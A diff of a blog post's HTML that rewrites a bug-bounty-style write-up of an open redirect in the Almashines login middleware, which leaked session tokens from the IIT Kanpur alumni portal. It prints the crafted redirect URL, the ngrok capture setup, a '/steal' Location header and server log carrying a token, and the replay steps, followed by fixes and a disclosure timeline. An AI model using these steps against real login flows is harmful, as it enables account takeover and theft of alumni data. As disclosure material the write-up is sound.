@@ -36,27 +36,17 @@
         </header>
 
         <section class="body prose">
-          <p>almashines is a saas middleware that institutions use so they don't have to build their own social login flows from scratch. instead of every alumni portal or college site writing its own google oauth integration, they point at almashines with a client identifier, almashines handles the google side, and then hands back a session token that the consuming application understands. the iit kanpur alumni portal at portal.iitkalumni.org was one of those consumers: an angularjs single-page app talking to a php backend that in turn talked to almashines.</p>
+          <p>This is a write-up of an open redirect in Almashines that let anyone take over accounts on the IIT Kanpur alumni portal.</p>
 
-          <p>this was never a flaw in oauth itself or in how google behaves. google did exactly what it's supposed to do. the problem lived entirely in the almashines middleware and in the way the consuming application was allowed to supply an untrusted post-login redirect destination with no validation or cryptographic protection. i'll explain the architecture first because the vulnerability only makes sense once you see how the flow is constructed.</p>
+          <p>Almashines is SaaS middleware that institutions use so they don't have to build their own social login. An alumni portal points at Almashines with a client identifier, Almashines handles the Google side, and then hands back a session token the portal understands.</p>
 
-          <h2>what happened when i reported it</h2>
+          <p>The IIT Kanpur alumni portal at <code>portal.iitkalumni.org</code> was one of those consumers: an AngularJS single-page app talking to a PHP backend, which in turn talked to Almashines.</p>
 
-          <p>on june 17 i got an email from amey karkare at the iit kanpur alumni office. he said the report had gone to almashines and they fixed it already. the thing was looked at and sorted in a day. the attached report says no one had used it before they closed it off.</p>
+          <p>To be clear up front: Google did exactly what it's supposed to do here. The bug lived in the Almashines middleware, in how it let the calling app supply a post-login destination with no validation or signature. It only makes sense once you see how the flow is built, so let's walk through it.</p>
 
-          <figure>
-            <img src="../assets/acknowledgementEmail.png" alt="acknowledgement email from iit kanpur dean confirming remediation by almashines" />
-          </figure>
+          <h2>Recon</h2>
 
-          <figure>
-            <img src="../assets/partOfConfidentialReport.png" alt="part of the confidential incident report from almashines showing status resolved" />
-          </figure>
-
-          <p>nice to see the almashines team and the alumni office jump on this so fast. the report spells out what they checked and the steps they took after.</p>
-
-          <h2>how the attack surface opened up</h2>
-
-          <p>the frontend was leaking the google client ids it was using right in the page source. that alone made mapping the attack surface easy, and it's the kind of thing that usually means the rest of the client-side assumptions are similarly relaxed.</p>
+          <p>The first thing I noticed was that the frontend leaks the Google client IDs it uses, right in the page source:</p>
 
           <pre><code>// from the main account?cid=785 html source
 var default_client_id = "682063331222-ff9vvbo4ec187oobbdoicqcluklhdrqa.apps.googleusercontent.com";
@@ -69,7 +59,9 @@ window.webClientId = {
 };
 </code></pre>
 
-          <p>when a user triggered social login the spa would call into the backend api exposed by the php layer and receive a fully constructed url pointing at almashines.</p>
+          <p>That alone makes mapping things easy. It's also usually a sign that the rest of the client-side assumptions are just as relaxed. 🤔</p>
+
+          <p>When a user clicks social login, the SPA calls the PHP backend and gets back a fully built URL pointing at Almashines:</p>
 
           <pre><code>POST /api/institutes/getSocialSignupUrls/1
 
@@ -79,78 +71,112 @@ window.webClientId = {
 }
 </code></pre>
 
-          <p>the od_base parameter was meant to tell the middleware where to send the user (and the freshly created session token) after google authentication completed. because it was being supplied by the client and passed through without any server-side whitelist, signature check, or tenant binding, an attacker could simply point it at their own server.</p>
+          <p>Note the <code>od_base</code> parameter. It tells the middleware where to send the user, along with the freshly minted session token, once Google auth completes.</p>
 
-          <h2>how the token gets out</h2>
+          <p>It comes from the client. Does anything on the server check it?</p>
 
-          <p>you craft a malicious initiation link with your own server in the od_base parameter and send it to a victim. they click it, complete the normal google consent flow, and almashines receives the code from google, mints its internal enc session token for the alumni portal, and then blindly issues a 302 redirect straight to the attacker-controlled destination, appending the token in the query string.</p>
+          <h2>Investigation</h2>
 
-          <pre><code>HTTP/1.1 302 Found
-Location: https://dislike-pacify-agreeable.ngrok-free.dev/steal?social_signup/resp2dm?enc=bdc413cd026d140626e8e27671cb998bec09a51c20f1ffc90da0f80104d473c1ce5c1bf1cdd1e0767c20f700347a39910a4a172ccb6f92dc6de6b282043d1ffa1197a773f97f7cdbbcab7ef2838f95ccdd27451ca35707f213182d1156fc9f94cb3f83c625fc5b7028a5ec6a05489549f9f71e03f05199d780c4ea7519d289bb
-</code></pre>
-
-          <p>your listener receives the request containing the enc value. once you have that token you can inject it into your own browser on the real alumni portal (usually by dropping it into localstorage or the key the angular app expects) and the application treats you as the authenticated victim. because the token was issued after google had already succeeded, any mfa or protections on the google side offered no help.</p>
-
-          <h2>reproduction</h2>
-
-          <p>i started by testing whether any validation existed at all. i pointed od_base at a raw attacker ip.</p>
+          <p>I started by checking whether any validation existed at all, and pointed <code>od_base</code> at a raw IP:</p>
 
           <pre><code>https://www.almashines.com/social_signup/odenr?source=google&cid=785&od_base=http%3A%2F%2F146.196.36.124%2Fsteal%3F
 </code></pre>
 
-          <p>after the google callback the state parameter already contained the attacker ip concatenated into it. that single observation proved that the middleware was taking the untrusted od_base value and stuffing it directly into the oauth state and redirect logic with no sanitisation.</p>
+          <p>After the Google callback, the attacker IP was already concatenated into the OAuth <code>state</code> parameter.</p>
 
-          <p>for a real capture i needed a trusted https endpoint because modern browsers block http redirects under hsts. the usual setup was enough.</p>
+          <p>So the middleware takes the untrusted <code>od_base</code> value and stuffs it straight into the state and redirect logic. No allowlist, no signature, no check that it belongs to the tenant (<code>cid</code>) that started the flow.</p>
+
+          <p>For a real capture we need an HTTPS endpoint, because browsers block the HTTP redirect under HSTS. The usual setup is enough:</p>
 
           <pre><code>python3 -m http.server 8080
 ngrok http 8080
 </code></pre>
 
-          <p>i then used the ngrok https url in the od_base (with a trailing question mark so the token would land cleanly as a query parameter). the 302 from almashines carried the full enc token. the python log caught the request immediately. the 404 response was expected; the only thing that mattered was that the token had left the trusted domain in the request line.</p>
+          <p>I put the ngrok HTTPS URL in <code>od_base</code>, with a trailing <code>?</code> so the token would land cleanly as a query parameter, and went through the login.</p>
+
+          <p>Almashines answered the Google callback with a 302 straight to my host:</p>
+
+          <pre><code>HTTP/1.1 302 Found
+Location: https://dislike-pacify-agreeable.ngrok-free.dev/steal?social_signup/resp2dm?enc=bdc413cd026d140626e8e27671cb998bec09a51c20f1ffc90da0f80104d473c1ce5c1bf1cdd1e0767c20f700347a39910a4a172ccb6f92dc6de6b282043d1ffa1197a773f97f7cdbbcab7ef2838f95ccdd27451ca35707f213182d1156fc9f94cb3f83c625fc5b7028a5ec6a05489549f9f71e03f05199d780c4ea7519d289bb
+</code></pre>
+
+          <p>And the Python server caught it immediately:</p>
 
           <pre><code>127.0.0.1 - - [14/Jun/2026 09:38:31] "GET /steal?social_signup/resp2dm?enc=bdc413cd026d140626e8e27671cb998bec09a51c20f1ffc90da0f80104d473c1ce5c1bf1cdd1e0767c20f700347a39910a4a172ccb6f92dc6de6b282043d1ffa1197a773f97f7cdbbcab7ef2838f95ccdd27451ca35707f213182d1156fc9f94cb3f83c625fc5b7028a5ec6a05489549f9f71e03f05199d780c4ea7519d289bb HTTP/1.1" 404 -
 </code></pre>
 
-          <figure>
-            <img src="../assets/almashine-email.png" alt="disclosure email sent to alumni office and almashines contact" />
-            <figcaption>report sent june 14 with full details and poc steps.</figcaption>
-          </figure>
+          <p>The 404 is expected. All that matters is that the <code>enc</code> token left the trusted domain in the request line.</p>
 
-          <p>the network tab showed the 302 leaving the trusted domain with the token visible in the location.</p>
+          <p>Here's the 302 in the network tab, with the token visible in the <code>Location</code> header:</p>
 
           <figure>
             <img src="../assets/almashine-netlog.png" alt="browser network tab showing the 302 redirect carrying the enc token" />
             <figcaption>the redirect response with the enc token visible to the attacker host.</figcaption>
           </figure>
 
-          <p>the local server confirmed the token had arrived.</p>
+          <p>And the same token arriving at the local server:</p>
 
           <figure>
             <img src="../assets/almashine-serverlog.png" alt="python http server log capturing the token in the request path" />
             <figcaption>local server log proving the enc value left the trusted domain.</figcaption>
           </figure>
 
-          <p>with the enc value in hand it was straightforward to replay it on the real portal and assume the victim's session.</p>
+          <p>With the <code>enc</code> value in hand, replaying it on the real portal was straightforward. You drop it into <code>localStorage</code> (or whichever key the Angular app expects), and the portal treats you as the victim.</p>
 
-          <h2>impact and the actual architectural problem</h2>
+          <h2>The attack</h2>
 
-          <p>any user who could be tricked into clicking the link would have their account fully taken over. the alumni portal contained real personally identifiable information, employment history, phone numbers, addresses, and educational records for iit kanpur alumni. because it was the official alumni association site, people naturally trusted "login with google" links that appeared to come from their college network.</p>
+          <p>Put together, it looks like this. You craft a login link with your own server in <code>od_base</code> and send it to someone.</p>
 
-          <p>the consequences went beyond a single user. once an attacker has a valid enc token they can scale the attack if they can get victims to click (phishing, malicious links in email, etc.). no mfa protections on the google side helped because the session token was minted after google authentication had already succeeded.</p>
+          <p>They click it and go through the normal Google consent screen. Almashines gets the code from Google, mints its <code>enc</code> session token for the alumni portal, and 302s to your server with the token in the query string.</p>
 
-          <p>the cvss v3.1 base score was 9.1 (critical). the cwe was 601 for open redirect leading to a dangling session pointer and account takeover. the root cause was architectural: a multi-tenant auth saas was accepting a completely caller-controlled post-auth destination for the session token with zero enforcement that the destination actually belonged to the tenant (the cid) that started the flow. the consuming spa and php backend simply built and exposed the social signup url containing that parameter.</p>
+          <p>What about MFA? It doesn't help. The token is minted after Google has already succeeded.</p>
 
-          <h2>fix</h2>
+          <h2>Impact</h2>
 
-          <p>the od_base parameter (or whatever name the post-auth return destination uses) must be validated server-side against a strict allowlist that is keyed to the specific cid or tenant. it should not be possible for the client, or an attacker replaying the initiation, to make the middleware issue a 302 that carries the freshly minted enc token to an arbitrary origin.</p>
+          <p>Any user who clicked the link would have their account taken over.</p>
 
-          <p>the ideal fix is to stop letting the caller control the final destination for the token altogether. when the social flow is initiated, record the intended return target server-side (bound to the initiation session or a short-lived signed value) and only permit the final redirect that carries the enc token to go to that pre-approved target.</p>
+          <p>The portal holds real personal data for IIT Kanpur alumni: employment history, phone numbers, addresses and educational records. And since it's the official alumni association site, people naturally trust a "Login with Google" link that seems to come from their college.</p>
 
-          <p>if the saas model genuinely requires dynamic post-auth targets for its customers, the parameter must be cryptographically signed by the legitimate backend at the moment the social signup url is generated. the almashines middleware must verify that signature before it issues the redirect containing the session token.</p>
+          <p>It also scales. Anyone who can get links in front of alumni (phishing, email) can repeat it per victim.</p>
 
-          <p>binding the issued enc token to the original origin (so it is only usable from the expected alumni portal domain) would also prevent simple replay attacks on attacker-controlled hosts.</p>
+          <p>The CVSS v3.1 base score is 9.1 (critical), CWE-601: an open redirect leading to session token leakage and account takeover.</p>
 
-          <p class="note">the full report, including the leaked client ids from the spa html, the exact malicious initiation urls, the polluted state parameter on the google callback, the 302 location header carrying the enc token, the server access logs showing the exfiltration, and the complete reproduction steps, was sent to contact@almashines.com, alumni_office@iitk.ac.in and dora@iitk.ac.in on 14 june 2026. the issue was resolved within 24 hours, with official acknowledgement from the alumni office confirming full remediation and updated security measures.</p>
+          <p>The root cause is in the design. A multi-tenant auth service accepted a completely caller-controlled destination for the session token, and never checked that the destination belonged to the tenant that started the flow. The SPA and PHP backend just built and exposed the URL containing it.</p>
+
+          <h2>Fix</h2>
+
+          <p>The post-auth destination (<code>od_base</code>, or whatever the parameter is called) has to be validated server-side, against a strict allowlist keyed to the <code>cid</code>. Neither the client nor someone replaying the initiation should be able to make the middleware 302 a fresh <code>enc</code> token to an arbitrary origin.</p>
+
+          <p>Better still, don't let the caller choose the destination at all. Record the return target server-side when the flow starts, bound to that session or to a short-lived signed value, and only allow the final redirect to go there.</p>
+
+          <p>If the SaaS model really does need dynamic targets per customer, the legitimate backend should sign the parameter when it generates the signup URL, and Almashines should verify the signature before issuing the redirect.</p>
+
+          <p>Binding the <code>enc</code> token to the portal's origin would also stop simple replay from an attacker's host.</p>
+
+          <h2>Disclosure</h2>
+
+          <p>I sent the report on June 14 with full details and PoC steps:</p>
+
+          <figure>
+            <img src="../assets/almashine-email.png" alt="disclosure email sent to alumni office and almashines contact" />
+            <figcaption>report sent june 14 with full details and poc steps.</figcaption>
+          </figure>
+
+          <p>On June 17 I got an email from Amey Karkare at the IIT Kanpur alumni office. The report had gone to Almashines and they had already fixed it, within a day.</p>
+
+          <figure>
+            <img src="../assets/acknowledgementEmail.png" alt="acknowledgement email from iit kanpur dean confirming remediation by almashines" />
+          </figure>
+
+          <p>Their incident report spells out what they checked and the steps they took after. It also says nobody had used the bug before it was closed.</p>
+
+          <figure>
+            <img src="../assets/partOfConfidentialReport.png" alt="part of the confidential incident report from almashines showing status resolved" />
+          </figure>
+
+          <p>It was nice to see the Almashines team and the alumni office jump on this so fast. 🙏</p>
+
+          <p class="note">The full report went to contact@almashines.com, alumni_office@iitk.ac.in and dora@iitk.ac.in on 14 June 2026. It included the client IDs leaked from the SPA HTML, the malicious initiation URLs, the polluted state parameter on the Google callback, the 302 <code>Location</code> header carrying the <code>enc</code> token, the server logs showing the exfiltration, and the full reproduction steps.</p>
         </section>
         <p class="end-mark" aria-hidden="true">&#8718;</p>
         <nav class="post-nav" aria-label="more posts">
